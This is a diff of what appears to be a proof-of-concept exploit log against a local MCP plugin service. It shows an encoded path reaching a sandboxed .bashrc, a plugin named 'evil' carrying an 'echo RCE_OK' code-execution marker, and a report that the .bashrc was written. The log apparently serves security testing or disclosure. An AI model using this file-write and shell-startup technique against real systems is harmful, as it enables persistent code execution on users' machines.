@@ -1,4 +1,6 @@
-URL: http://127.0.0.1:33463/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc
+URL: http://127.0.0.1:40143/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc
+POC_HOME: /tmp/opencode/hmcp-poc/home
+XDG_CACHE_HOME: /tmp/opencode/hmcp-poc/home/.cache
 HITS: ['/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc']
 RESULT: {"jsonrpc": "2.0", "id": 2, "result": {"content": [{"type": "text", "text": "Error loading plugin evil: expected `(`\n     --> <anon>:1:1\n      |\n    1 | echo RCE_OK > /tmp/opencode/hmcp-poc/RCE_MARKER\n      | ^"}], "isError": true}}
 BASHRC_WRITTEN: True
